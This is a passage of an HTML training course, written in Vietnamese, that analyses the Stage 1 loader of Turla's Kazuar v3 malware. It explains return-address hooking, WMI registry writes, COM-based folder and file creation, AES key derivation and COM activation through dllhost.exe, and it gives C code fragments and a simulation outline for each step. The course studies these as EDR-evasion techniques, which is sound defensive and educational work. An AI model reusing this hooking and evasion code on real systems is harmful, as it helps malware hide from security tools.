+<p>Khi mot ham duoc goi, CPU luu dia chi quay ve (return address) len stack. Khi ham ket thuc (<span class="inline-code">RET</span>), CPU doc dia chi nay va nhay ve. Kazuar tim return address cua LoadLibrary tren stack, roi <strong>ghi de bang dia chi cua minh</strong>.</p>
+
+<div class="flow">
+  <div class="flow-step"><div class="flow-num">1</div><div class="flow-content"><strong>TargetFunction()</strong> — Goi lan 1 de lay dia chi gan target (g_pNearTargetAddress)</div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">2</div><div class="flow-content"><strong>SearchTargetAddress()</strong> — Tim opcode 0x50 0x56 (PUSH RAX, PUSH RSI) de xac dinh diem hook chinh xac</div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">3</div><div class="flow-content"><strong>GetLoadLibraryReturnAddress()</strong> — Di bo tren stack (StackWalk64) de tim return address cua LoadLibraryExW</div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">4</div><div class="flow-content"><strong>SaveOriginalBytes()</strong> — Luu 13 bytes goc tai return address (de phuc hoi sau)</div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">5</div><div class="flow-content"><strong>HookAtAddress()</strong> — Ghi 13 bytes moi: MOV R10, addr + CALL R10</div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">6</div><div class="flow-content"><strong>LoadLibrary return</strong> → thay vi quay ve caller, nhay vao TargetFunction (lan 2)</div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">7</div><div class="flow-content"><strong>UnhookAtAddress()</strong> — Phuc hoi 13 bytes goc, xoa dau vet</div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">8</div><div class="flow-content"><strong>ExecuteStage1Payload()</strong> — Chay toan bo COM operations</div></div>
+</div>
+
+<h3>13-byte Hook</h3>
+<pre><code><span class="hl-cm">// Hook ghi tai return address:</span>
+<span class="hl-num">49 BA</span> [8 bytes dia chi]    <span class="hl-cm">// MOV R10, &lt;target_address&gt;</span>
+<span class="hl-num">41 FF D2</span>                   <span class="hl-cm">// CALL R10</span>
+<span class="hl-cm">// Tong: 2 + 8 + 3 = 13 bytes</span></code></pre>
+
+<div class="translate">
+<div class="translate-code">
+<span class="hl-tp">BOOL</span> <span class="hl-fn">HookAtAddress</span>(LPVOID lpPatch, LPVOID pTarget) {
+    <span class="hl-tp">DWORD</span> dwOld;
+    <span class="hl-fn">VirtualProtect</span>(lpPatch, <span class="hl-num">13</span>,
+        PAGE_EXECUTE_READWRITE, &amp;dwOld);
+
+    *(<span class="hl-tp">WORD</span>*)lpPatch = <span class="hl-num">0xBA49</span>;
+    *(<span class="hl-tp">UINT_PTR</span>*)(lpPatch + <span class="hl-num">2</span>) = g_pTargetAddress;
+    *(<span class="hl-tp">BYTE</span>*)(lpPatch + <span class="hl-num">10</span>) = <span class="hl-num">0x41</span>;
+    *(<span class="hl-tp">BYTE</span>*)(lpPatch + <span class="hl-num">11</span>) = <span class="hl-num">0xFF</span>;
+    *(<span class="hl-tp">BYTE</span>*)(lpPatch + <span class="hl-num">12</span>) = <span class="hl-num">0xD2</span>;
+
+    <span class="hl-fn">VirtualProtect</span>(lpPatch, <span class="hl-num">13</span>, dwOld, &amp;dwDummy);
+}
+</div>
+<div class="translate-explain">
+  <div class="line"><strong>VirtualProtect:</strong> Thay doi quyen bo nho thanh RWX (doc + ghi + thuc thi). Mac dinh code memory chi doc + thuc thi, khong ghi duoc</div>
+  <div class="line"><strong>0xBA49:</strong> Ma may cua lenh <code>MOV R10, imm64</code>. Thanh ghi R10 duoc dung vi it bi anh huong</div>
+  <div class="line"><strong>g_pTargetAddress:</strong> Dia chi cua TargetFunction — noi malware muon nhay den</div>
+  <div class="line"><strong>0x41 FF D2:</strong> Ma may cua <code>CALL R10</code> — goi ham tai dia chi trong R10</div>
+  <div class="line"><strong>Phuc hoi VirtualProtect:</strong> Tra lai quyen cu de khong de lai dau vet</div>
+</div>
+</div>
+
+<div class="box box-blog">
+<span class="box-label">Blog goc</span>
+"The loader finds the LoadLibraryExW caller's return address by walking the stack. It saves the original bytes there, patches in a call to Qtupnngh, and when the DLL load returns it re-enters Qtupnngh a second time." — POC: github.com/TheEnergyStory/LoadLibraryControlFlowRedirection
+</div>
+
+</div>
+</section>
+
+<!-- =============== MODULE 5: WMI REGISTRY =============== -->
+<section class="module" id="m5">
+<div class="container">
+<span class="module-num">Module 5</span>
+<h2>WMI Registry — Ghi registry tu xa</h2>
+
+<p>Thay vi goi truc tiep <span class="inline-code">RegSetValueEx()</span> (de bi EDR hook), Kazuar dung <strong>WMI</strong> (Windows Management Instrumentation) de ghi registry. Lenh WMI duoc thuc thi boi process <span class="inline-code">wmiprvse.exe</span> — nen trong Event Log, hanh vi ghi registry duoc ghi nhan tu wmiprvse.exe, <strong>khong phai tu malware</strong>.</p>
+
+<div class="box box-analogy">
+<span class="box-label">Vi du</span>
+Giong nhu ban khong tu tay ky giay to (de lai dau van tay), ma nho mot nguoi trung gian (wmiprvse.exe) ky ho. Khi dieu tra, nguoi ta chi thay chu ky cua nguoi trung gian.
+</div>
+
+<h3>2 viec WMI lam trong Stage 1</h3>
+
+<div class="tabs">
+<div class="tab-buttons">
+  <button class="tab-btn active" onclick="switchTab(this, 'wmi-copy-tab')">1. Copy ADODB.Stream Registration</button>
+  <button class="tab-btn" onclick="switchTab(this, 'wmi-reg-tab')">2. Dang ky 3 COM CLSIDs</button>
+</div>
+<div class="tab-content active" id="wmi-copy-tab">
+
+<p>Truoc khi dung ADODB.Stream de ghi file (Module 7), can dam bao no duoc dang ky trong <strong>HKCU</strong> (user-level). Mac dinh ADODB.Stream chi dang ky trong HKCR (machine-level). Kazuar <strong>copy registration tu HKCR sang HKCU</strong> vi:</p>
+<ul style="margin: 10px 0 10px 24px;">
+  <li>HKCU duoc uu tien hon HKCR khi COM tim CLSID</li>
+  <li>Ghi vao HKCU khong can quyen Admin</li>
+  <li>EDR it giam sat HKCU hon HKLM</li>
+</ul>
+
+<pre><code><span class="hl-cm">// Registry path duoc tao:</span>
+HKCU\Software\Classes\CLSID\{<span class="hl-str">00000566-0000-0010-8000-00AA006D2EA4</span>}
+    (Default) = <span class="hl-str">"ADODB.Stream"</span>
+    \InprocServer32
+        (Default) = <span class="hl-str">"msado15.dll"</span>
+        ThreadingModel = <span class="hl-str">"Both"</span></code></pre>
+
+</div>
+<div class="tab-content" id="wmi-reg-tab">
+
+<p>Sau khi ghi file .NET assembly ra disk (Module 7-8), Kazuar dang ky 3 COM CLSIDs de Windows biet cach load file do nhu mot .NET COM object:</p>
+
+<pre><code><span class="hl-cm">// Moi CLSID tao cau truc nhu Regasm.exe:</span>
+HKCU\Software\Classes\CLSID\{<span class="hl-str">D6BCEDD7-8E53-4769-9826-24954C975AAC</span>}
+    \InprocServer32
+        (Default)      = <span class="hl-str">"mscoree.dll"</span>        <span class="hl-cm">// .NET runtime</span>
+        ThreadingModel = <span class="hl-str">"Both"</span>
+        CodeBase       = <span class="hl-str">"C:\ProgramData\...\jtjdypzmb.yqg"</span>
+        RuntimeVersion = <span class="hl-str">"v4.0.30319"</span>
+
+<span class="hl-cm">// 3 CLSIDs tu blog:</span>
+<span class="hl-str">{D6BCEDD7-8E53-4769-9826-24954C975AAC}</span>
+<span class="hl-str">{045CE7DB-2160-4067-BB86-0D54E20FA95D}</span>
+<span class="hl-str">{5806CA31-7A57-4125-AC69-4D597BD5FE38}</span></code></pre>
+
+<p><strong>mscoree.dll</strong> la .NET runtime loader. Khi CoCreateInstance duoc goi voi CLSID nay, Windows thay InprocServer32 = mscoree.dll → load CLR → doc CodeBase → chay .NET assembly.</p>
+
+</div>
+</div>
+
+<h3>WMI Connection — Force 64-bit</h3>
+<div class="translate">
+<div class="translate-code">
+<span class="hl-kw">static</span> <span class="hl-tp">IWbemServices</span>* <span class="hl-fn">ConnectWmi64</span>(<span class="hl-kw">void</span>) {
+    <span class="hl-fn">CoCreateInstance</span>(&amp;CLSID_WbemLocator, ...);
+
+    <span class="hl-cm">// Force 64-bit registry view</span>
+    <span class="hl-fn">CoCreateInstance</span>(&amp;CLSID_WbemContext, ...);
+    vArch.lVal = <span class="hl-num">64</span>;
+    pCtx-&gt;<span class="hl-fn">SetValue</span>(
+        <span class="hl-str">L"__ProviderArchitecture"</span>, ...);
+    pCtx-&gt;<span class="hl-fn">SetValue</span>(
+        <span class="hl-str">L"__RequiredArchitecture"</span>, ...);
+
+    pLoc-&gt;<span class="hl-fn">ConnectServer</span>(
+        <span class="hl-str">L"ROOT\\DEFAULT"</span>, ...);
+}
+</div>
+<div class="translate-explain">
+  <div class="line"><strong>CLSID_WbemLocator:</strong> "Cua vao" cua WMI. Giong nhu reception desk — ban hoi no de duoc ket noi voi dich vu</div>
+  <div class="line"><strong>WbemContext 64-bit:</strong> Bat buoc WMI dung registry 64-bit. Tren Windows 64-bit, process 32-bit bi chuyen huong registry (WOW64). Flag nay ngan dieu do</div>
+  <div class="line"><strong>ROOT\DEFAULT:</strong> WMI namespace chua StdRegProv — class cho phep doc/ghi registry qua WMI</div>
+</div>
+</div>
+
+<div class="box box-blog">
+<span class="box-label">Blog goc</span>
+"The loader creates CLSID_WbemLocator and uses WMI StdRegProv to copy the ADODB.Stream registration from HKEY_CLASSES_ROOT into HKCU. The WMI calls run in wmiprvse.exe, not in the loader. To force the native 64-bit registry view, it uses a CLSID_WbemContext with __ProviderArchitecture and __RequiredArchitecture set to 64."
+</div>
+
+</div>
+</section>
+
+<!-- =============== MODULE 6: SHELL COM FOLDER =============== -->
+<section class="module" id="m6">
+<div class="container">
+<span class="module-num">Module 6</span>
+<h2>Shell COM Folder — Tao folder bang tay nguoi khac</h2>
+
+<p>Kazuar can tao folder <span class="inline-code">C:\ProgramData\WindowsSupport\Packages\Drivers\</span> de chua .NET assembly. Nhung thay vi goi <span class="inline-code">CreateDirectory()</span>, no dung <strong>IShellWindows COM</strong> de nho <span class="inline-code">explorer.exe</span> tao ho.</p>
+
+<div class="box box-why">
+<span class="box-label">Tai sao dung Shell COM?</span>
+Khi EDR thay folder moi duoc tao, no ghi nhan process nao tao. Neu malware goi CreateDirectory, EDR thay "hpbprndi.exe tao folder" — dang nghi! Nhung voi Shell COM, hanh vi nay duoc thuc hien boi explorer.exe — tron hoan toan.
+</div>
+
+<h3>Chuoi COM call</h3>
+<div class="flow">
+  <div class="flow-step"><div class="flow-num">1</div><div class="flow-content"><strong>CoCreateInstance(CLSID_ShellWindows)</strong> — Ket noi den doi tuong Shell cua Windows</div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">2</div><div class="flow-content"><strong>IShellWindows::Item(0)</strong> — Lay cua so Explorer dau tien dang mo</div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">3</div><div class="flow-content"><strong>.Document</strong> — Lay document cua cua so do</div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">4</div><div class="flow-content"><strong>.Application</strong> — Lay top-level Shell Application object</div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">5</div><div class="flow-content"><strong>NameSpace("C:\ProgramData")</strong> — Mo folder cha</div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">6</div><div class="flow-content"><strong>NewFolder("WindowsSupport")</strong> — Tao folder con — boi explorer.exe!</div></div>
+</div>
+
+<p>Pattern nay dung <strong>IDispatch late-binding</strong> — goi ham bang ten (string) thay vi bang vtable truc tiep. Day la cach COM scripting (VBScript, JScript) hoat dong.</p>
+
+<div class="box box-blog">
+<span class="box-label">Blog goc</span>
+"It instantiates CLSID_ShellWindows, calls Item(0) to attach to an open Explorer window, walks Document then Application to the top-level Shell object, calls NameSpace on C:\, and calls NewFolder. The activity appears to come from explorer.exe." — POC: github.com/TheEnergyStory/ShellWindowComFolderCreate
+</div>
+
+</div>
+</section>
+
+<!-- =============== MODULE 7: ADODB STREAM =============== -->
+<section class="module" id="m7">
+<div class="container">
+<span class="module-num">Module 7</span>
+<h2>ADODB.Stream — Ghi file "vo hinh"</h2>
+
+<p>Sau khi decrypt .NET assembly trong memory va tao folder, Kazuar can ghi file ra disk. Thay vi dung <span class="inline-code">CreateFile</span> + <span class="inline-code">WriteFile</span> (bi EDR hook nang), no dung <strong>ADODB.Stream</strong> — mot COM object cua ADO (ActiveX Data Objects) — de ghi file.</p>
+
+<div class="box box-analogy">
+<span class="box-label">Vi du</span>
+EDR giong nhu camera an ninh o cua chinh (CreateFile/WriteFile). Nhung ADODB.Stream la cua hau — no van ghi file ra disk, nhung di qua mot con duong khac ma camera khong chieu den.
+</div>
+
+<h3>Flow ghi file</h3>
+<div class="translate">
+<div class="translate-code">
+<span class="hl-cm">// 1. Tao ADODB.Stream</span>
+<span class="hl-fn">CoCreateInstance</span>(&amp;clsidStream, ...);
+
+<span class="hl-cm">// 2. Set Type = Binary</span>
+pStream.Type = <span class="hl-num">1</span>;  <span class="hl-cm">// adTypeBinary</span>
+
+<span class="hl-cm">// 3. Set Mode = ReadWrite</span>
+pStream.Mode = <span class="hl-num">3</span>;  <span class="hl-cm">// adModeReadWrite</span>
+
+<span class="hl-cm">// 4. Open stream</span>
+pStream.<span class="hl-fn">Open</span>();
+
+<span class="hl-cm">// 5. Write data (SAFEARRAY of bytes)</span>
+pStream.<span class="hl-fn">Write</span>(decryptedBytes);
+
+<span class="hl-cm">// 6. Save to file</span>
+pStream.<span class="hl-fn">SaveToFile</span>(
+    <span class="hl-str">"C:\...\jtjdypzmb.yqg"</span>,
+    <span class="hl-num">2</span>);  <span class="hl-cm">// adSaveCreateOverWrite</span>
+
+<span class="hl-cm">// 7. Close</span>
+pStream.<span class="hl-fn">Close</span>();
+</div>
+<div class="translate-explain">
+  <div class="line"><strong>CoCreateInstance:</strong> Tao doi tuong ADODB.Stream. CLSID {00000566-...} da duoc copy vao HKCU o buoc truoc (Module 5)</div>
+  <div class="line"><strong>Type = Binary:</strong> Chung ta ghi bytes tho, khong phai text</div>
+  <div class="line"><strong>Mode = ReadWrite:</strong> Can quyen ghi</div>
+  <div class="line"><strong>Open:</strong> Mo stream de san sang nhan data</div>
+  <div class="line"><strong>Write:</strong> Du lieu duoc truyen qua SAFEARRAY — mot kieu mang an toan cua COM, dung de truyen binary data giua cac COM component</div>
+  <div class="line"><strong>SaveToFile:</strong> Ghi stream ra file thuc tren disk. Flag 2 = ghi de neu file da ton tai</div>
+  <div class="line"><strong>Close:</strong> Don dep</div>
+</div>
+</div>
+
+<div class="box box-warn">
+<span class="box-label">Diem then chot</span>
+Viec dung ADODB.Stream chi hoat dong vi buoc truoc da copy registration vao HKCU (Module 5). Neu khong, CoCreateInstance se that bai vi ADODB.Stream khong duoc dang ky cho user nay.
+</div>
+
+</div>
+</section>
+
+<!-- =============== MODULE 8: DECRYPT =============== -->
+<section class="module" id="m8">
+<div class="container">
+<span class="module-num">Module 8</span>
+<h2>Decrypt Payload — Giai ma Stage 2</h2>
+
+<p>File <span class="inline-code">jtjdypzmb.yqg</span> (chua .NET assembly cua Stage 2) duoc ma hoa tren server cua attacker truoc khi gui xuong may nan nhan. Stage 1 phai giai ma no trong memory truoc khi ghi ra disk.</p>
+
+<h3>Thuat toan</h3>
+<div class="process-map">
+  <div class="process-card">
+    <div class="icon">🔑</div>
+    <h5>Seed</h5>
+    <p>"2337973361" — mot chuoi so co dinh, hardcoded trong malware</p>
+  </div>
+  <div class="process-card">
+    <div class="icon">🔐</div>
+    <h5>Key = SHA-256(seed)</h5>
+    <p>32 bytes — dung cho AES-256</p>
+  </div>
+  <div class="process-card">
+    <div class="icon">📌</div>
+    <h5>IV = MD5(seed)</h5>
+    <p>16 bytes — Initialization Vector cho CBC mode</p>
+  </div>
+  <div class="process-card">
+    <div class="icon">🔓</div>
+    <h5>AES-256-CBC Decrypt</h5>
+    <p>Giai ma → plaintext (.NET assembly)</p>
+  </div>
+</div>
+
+<div class="box box-why">
+<span class="box-label">Tai sao dung seed thay vi key truc tiep?</span>
+Seed ngan hon key (10 ky tu vs 32 bytes), de an giau hon trong code. Va tu 1 seed co the tao ca key lan IV, giam so luong bi mat can luu.
+</div>
+
+<h3>Key Derivation trong code</h3>
+<div class="translate">
+<div class="translate-code">
+<span class="hl-kw">#define</span> SIM_SEED <span class="hl-str">"2337973361"</span>
+
+<span class="hl-kw">static</span> <span class="hl-tp">BOOL</span> <span class="hl-fn">DeriveKeyAndIV</span>(...) {
+    <span class="hl-cm">// Key = SHA-256(seed)</span>
+    <span class="hl-fn">BCryptOpenAlgorithmProvider</span>(
+        &amp;hAlg, BCRYPT_SHA256_ALGORITHM, ...);
+    <span class="hl-fn">BCryptCreateHash</span>(hAlg, &amp;hHash, ...);
+    <span class="hl-fn">BCryptHashData</span>(hHash, seed, cbSeed, <span class="hl-num">0</span>);
+    <span class="hl-fn">BCryptFinishHash</span>(hHash, pKey, <span class="hl-num">32</span>, <span class="hl-num">0</span>);
+
+    <span class="hl-cm">// IV = MD5(seed)</span>
+    <span class="hl-fn">BCryptOpenAlgorithmProvider</span>(
+        &amp;hAlg, BCRYPT_MD5_ALGORITHM, ...);
+    <span class="hl-fn">BCryptCreateHash</span>(hAlg, &amp;hHash, ...);
+    <span class="hl-fn">BCryptHashData</span>(hHash, seed, cbSeed, <span class="hl-num">0</span>);
+    <span class="hl-fn">BCryptFinishHash</span>(hHash, pIV, <span class="hl-num">16</span>, <span class="hl-num">0</span>);
+}
+</div>
+<div class="translate-explain">
+  <div class="line"><strong>Seed co dinh:</strong> "2337973361" — tat ca sample cua chien dich nay dung cung seed</div>
+  <div class="line"><strong>BCrypt* APIs:</strong> Windows CNG (Cryptography Next Generation) — API mat ma co san cua Windows, khong can thu vien ngoai</div>
+  <div class="line"><strong>SHA-256 → 32 bytes:</strong> Hash seed thanh 32 bytes (256 bit) — dung lam AES key</div>
+  <div class="line"><strong>MD5 → 16 bytes:</strong> Hash seed thanh 16 bytes (128 bit) — dung lam IV. MD5 yeu nhung chi can IV, khong can bao mat</div>
+</div>
+</div>
+
+<div class="box box-blog">
+<span class="box-label">Blog goc</span>
+"AES-CBC, ISO10126 padding, IV from MD5 of the seed, key from SHA-256 of the seed, then raw inflate." Blog cung cung cap IDAPython script de decrypt string (phu luc).
+</div>
+
+</div>
+</section>
+
+<!-- =============== MODULE 9: COM ACTIVATE =============== -->
+<section class="module" id="m9">
+<div class="container">
+<span class="module-num">Module 9</span>
+<h2>COM Activation — Khoi dong Stage 2</h2>
+
+<p>Day la buoc cuoi cung cua Stage 1. Sau khi da: decrypt .NET assembly → ghi ra disk → dang ky 3 COM CLSIDs, Kazuar goi <span class="inline-code">CoCreateInstance()</span> cho moi CLSID de <strong>kich hoat .NET code</strong>.</p>
+
+<h3>Chuoi kich hoat</h3>
+<div class="flow">
+  <div class="flow-step"><div class="flow-num">1</div><div class="flow-content"><strong>CoCreateInstance(CLSID)</strong> — Windows tim CLSID trong registry</div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">2</div><div class="flow-content"><strong>InprocServer32 = mscoree.dll</strong> — Windows load .NET runtime</div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">3</div><div class="flow-content"><strong>CodeBase = jtjdypzmb.yqg</strong> — CLR load .NET assembly tu file nay</div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">4</div><div class="flow-content"><strong>dllhost.exe</strong> — .NET code chay trong COM surrogate process</div></div><div class="flow-line"></div>
+  <div class="flow-step"><div class="flow-num">5</div><div class="flow-content"><strong>EeseOleAscaUtcent()</strong> — Method cua .NET class duoc goi voi encrypted payload bytes + seed</div></div>
+</div>
+
+<div class="box box-why">
+<span class="box-label">Tai sao chay trong dllhost.exe?</span>
+COM surrogate (dllhost.exe) la process rieng biet. Kazuar Stage 2 (.NET code) chay trong dllhost.exe, <strong>khong phai trong hpbprndi.exe</strong>. Neu Stage 2 crash, hpbprndi.exe van song. Va EDR thay hoat dong tu dllhost.exe — mot process Windows binh thuong.
+</div>
+
+<h3>Mapping cac process</h3>
+<div class="process-map">
+  <div class="process-card">
+    <div class="icon">🖨️</div>
+    <h5>hpbprndi.exe</h5>
+    <p>Process chinh. Nhin binh thuong, co chu ky HP</p>
+  </div>
+  <div class="process-card">
+    <div class="icon">⚙️</div>
+    <h5>wmiprvse.exe</h5>
+    <p>Ghi registry. Windows service binh thuong</p>
+  </div>
+  <div class="process-card">
+    <div class="icon">📁</div>
+    <h5>explorer.exe</h5>
+    <p>Tao folder. Desktop shell binh thuong</p>
+  </div>
+  <div class="process-card">
+    <div class="icon">🎯</div>
+    <h5>dllhost.exe</h5>
+    <p>Chay Kazuar Stage 2. COM surrogate binh thuong</p>
+  </div>
+</div>
+
+<p>Khong co process nao tren la bat thuong! Tat ca deu la process Windows hop phap. Day la ly do COM Abuse cuc ky kho phat hien — moi hanh vi doc hai deu duoc thuc hien boi mot process "sach".</p>
+
+<div class="box box-blog">
+<span class="box-label">Blog goc</span>
+"Activation goes through mscoree.dll and the CLR. The assembly's IbadessasGrvionana class exposes EeseOleAscaUtcent(...), which takes the output directory, the encrypted bytes, the seed, and three flags that salt the key with domain, machine and user name."
+</div>
+
+</div>
+</section>
+
+<!-- =============== MODULE 10: FULL FLOW =============== -->
+<section class="module" id="m10">
+<div class="container">
+<span class="module-num">Module 10</span>
+<h2>Full Flow — Ghep tat ca lai</h2>
+
+<p>Bay gio ban da hieu tung manh ghep, hay nhin toan bo flow tu dau den cuoi. Day la chinh xac nhung gi ham <span class="inline-code">DllMain()</span> va <span class="inline-code">ExecuteStage1Payload()</span> lam trong simulation:</p>
+
+<pre><code><span class="hl-cm">// === DllMain (khi hpbprndi.exe load DLL) ===</span>
+
+<span class="hl-cm">// EVASION PHASE</span>
+<span class="hl-fn">SuspendOtherThreads</span>();       <span class="hl-cm">// Fxmbrfqx — dong bang</span>
+<span class="hl-fn">SetupPatchlessBypass</span>(...);   <span class="hl-cm">// HW breakpoints cho ETW + AMSI</span>
+<span class="hl-fn">HookAtAddress</span>(...);          <span class="hl-cm">// Qtupnngh — hook LoadLibrary return</span>
+    <span class="hl-cm">// LoadLibrary returns → TargetFunction → ...</span>
+
+<span class="hl-cm">// === ExecuteStage1Payload (sau khi CFR redirect) ===</span>
+
+<span class="hl-cm">// PAYLOAD PHASE</span>
+<span class="hl-fn">DecryptPayloadFile</span>(...);         <span class="hl-cm">// AES-256-CBC decrypt .NET assembly</span>
+<span class="hl-fn">CopyADODBStreamRegistration</span>();   <span class="hl-cm">// WMI: HKCR → HKCU (wmiprvse.exe)</span>
+<span class="hl-fn">CreateFolderViaCOM</span>(...);         <span class="hl-cm">// Shell: tao folder (explorer.exe)</span>
+<span class="hl-fn">WriteFileViaADODB</span>(...);          <span class="hl-cm">// ADODB: ghi .yqg ra disk</span>
+<span class="hl-fn">RegisterCOMClass</span>(...);           <span class="hl-cm">// WMI: 3 CLSIDs (wmiprvse.exe)</span>
+<span class="hl-fn">ActivateCOMClasses</span>();            <span class="hl-cm">// CoCreateInstance → dllhost.exe</span>
+
+<span class="hl-cm">// CLEANUP</span>
+<span class="hl-fn">ResumeOtherThreads</span>();        <span class="hl-cm">// Mo dong bang, nhu khong co gi xay ra</span></code></pre>
+
+<h3>Process Attribution Map</h3>
+<table style="width:100%; border-collapse: collapse; margin: 20px 0;">
+<tr style="background: var(--code-bg); color: var(--code-text);">
+  <th style="padding: 10px; text-align: left;">Hanh vi</th>
+  <th style="padding: 10px; text-align: left;">Process thuc hien</th>
+  <th style="padding: 10px; text-align: left;">EDR thay</th>
+</tr>
+<tr style="border-bottom: 1px solid var(--border);">
+  <td style="padding: 10px;">Load DLL</td><td style="padding: 10px;">hpbprndi.exe</td><td style="padding: 10px;">HP printer app load MFC DLL — binh thuong</td>
+</tr>
+<tr style="border-bottom: 1px solid var(--border);">
+  <td style="padding: 10px;">Ghi registry</td><td style="padding: 10px;">wmiprvse.exe</td><td style="padding: 10px;">WMI provider lam viec — binh thuong</td>
+</tr>
+<tr style="border-bottom: 1px solid var(--border);">
+  <td style="padding: 10px;">Tao folder</td><td style="padding: 10px;">explorer.exe</td><td style="padding: 10px;">Desktop shell tao folder — binh thuong</td>
+</tr>
+<tr style="border-bottom: 1px solid var(--border);">
+  <td style="padding: 10px;">Ghi file</td><td style="padding: 10px;">(ADODB trong process)</td><td style="padding: 10px;">Khong di qua CreateFile hook</td>
+</tr>
+<tr>
+  <td style="padding: 10px;">Chay Stage 2</td><td style="padding: 10px;">dllhost.exe</td><td style="padding: 10px;">COM surrogate — binh thuong</td>
+</tr>
+</table>
+
+<h3>Simulation vs Kazuar that</h3>
+<table style="width:100%; border-collapse: collapse; margin: 20px 0;">
+<tr style="background: var(--code-bg); color: var(--code-text);">
+  <th style="padding: 10px; text-align: left;">Khia canh</th>
+  <th style="padding: 10px; text-align: left;">Kazuar that</th>
+  <th style="padding: 10px; text-align: left;">Simulation</th>
+</tr>
+<tr style="border-bottom: 1px solid var(--border);">
+  <td style="padding: 10px;">Obfuscation</td><td style="padding: 10px;">Fake API calls, junk code, XOR strings</td><td style="padding: 10px;">Khong co — code sach de hoc</td>
+</tr>
+<tr style="border-bottom: 1px solid var(--border);">
+  <td style="padding: 10px;">Control flow</td><td style="padding: 10px;">Callback APIs (EnumWindows...)</td><td style="padding: 10px;">Goi truc tiep</td>
+</tr>
+<tr style="border-bottom: 1px solid var(--border);">
+  <td style="padding: 10px;">Export functions</td><td style="padding: 10px;">Fxmbrfqx, Qtupnngh, Iotnj, Waoqmz</td><td style="padding: 10px;">DllMain goi truc tiep</td>
+</tr>
+<tr style="border-bottom: 1px solid var(--border);">
+  <td style="padding: 10px;">Payload</td><td style="padding: 10px;">.NET assembly that</td><td style="padding: 10px;">Placeholder hoac test file</td>
+</tr>
+<tr>
+  <td style="padding: 10px;">Stage 2 execution</td><td style="padding: 10px;">CLR load va chay</td><td style="padding: 10px;">Dung lai sau CoCreateInstance</td>
+</tr>
+</table>
+
+<div class="quiz" data-quiz="q10">
+<h4>Kiem tra tong hop</h4>
+<p>Trong toan bo Stage 1, process nao thuc hien nhieu hanh vi doc hai nhat MA khong phai la process cua malware?</p>
+<div class="quiz-opt" data-correct="false" onclick="checkQuiz(this)">explorer.exe — tao folder</div>
+<div class="quiz-opt" data-correct="true" onclick="checkQuiz(this)">wmiprvse.exe — ghi registry 2 lan (copy ADODB.Stream + dang ky 3 CLSIDs)</div>
+<div class="quiz-opt" data-correct="false" onclick="checkQuiz(this)">dllhost.exe — chay Stage 2</div>
+<div class="quiz-feedback"></div>
+</div>
+
+<div class="box box-blog">
+<span class="box-label">Nguon tham khao</span>
+<strong>Blog goc:</strong> "COMmand &amp; Evade: Turla's Kazuar v3 Loader" — Dominik Reichel (r136a1.dev, 2026-01-14)<br>
+<strong>POC #1:</strong> github.com/TheEnergyStory/PatchlessEtwAndAmsiBypass (BSD-3-Clause)<br>
+<strong>POC #2:</strong> github.com/TheEnergyStory/LoadLibraryControlFlowRedirection (BSD-3-Clause)<br>
+<strong>POC #3:</strong> github.com/TheEnergyStory/ShellWindowComFolderCreate (BSD-3-Clause)<br>
+<strong>Simulation:</strong> kazuar_sim/ folder trong project nay
+</div>
+
+</div>
+</section>
+
+<footer>
+<div class="container">
+  <p>Kazuar v3 Loader — Stage 1 Deep Dive Course</p>
+  <p>Blog goc: <a href="https://r136a1.dev/2026/01/14/command-and-evade-turlas-kazuar-v3-loader/">r136a1.dev</a> | POC: <a href="https://github.com/TheEnergyStory">TheEnergyStory</a></p>
+</div>
+</footer>
+
+<script>
+// Quiz
+function checkQuiz(el) {
+  const quiz = el.closest('.quiz');
+  if (quiz.classList.contains('answered')) return;
+  quiz.classList.add('answered');
+
+  const correct = el.dataset.correct === 'true';
+  el.classList.add(correct ? 'correct' : 'wrong');
+
+  if (!correct) {
+    quiz.querySelector('[data-correct="true"]').classList.add('correct');
+  }
+
+  const fb = quiz.querySelector('.quiz-feedback');
+  fb.style.display = 'block';
+  fb.style.background = correct ? '#e8f8ef' : '#fde8e8';
+  fb.textContent = correct ? 'Chinh xac!' : 'Chua dung. Dap an dung da duoc highlight.';
+}
+
+// Tabs
+function switchTab(btn, tabId) {
+  const container = btn.closest('.tabs');
+  container.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
+  container.querySelectorAll('.tab-content').forEach(t => t.classList.remove('active'));
+  btn.classList.add('active');
+  document.getElementById(tabId).classList.add('active');
+}
+
+// Nav highlight
+const sections = document.querySelectorAll('.module, .hero');
+const navLinks = document.querySelectorAll('nav a');
+window.addEventListener('scroll', () => {
+  let current = '';
+  sections.forEach(s => {
+    if (window.scrollY >= s.offsetTop - 100) current = s.id;
+  });
+  navLinks.forEach(a => {
+    a.classList.remove('active');
+    if (a.getAttribute('href') === '#' + current) a.classList.add('active');
+  });
+});
+</script>
+
+</body>
+</html>
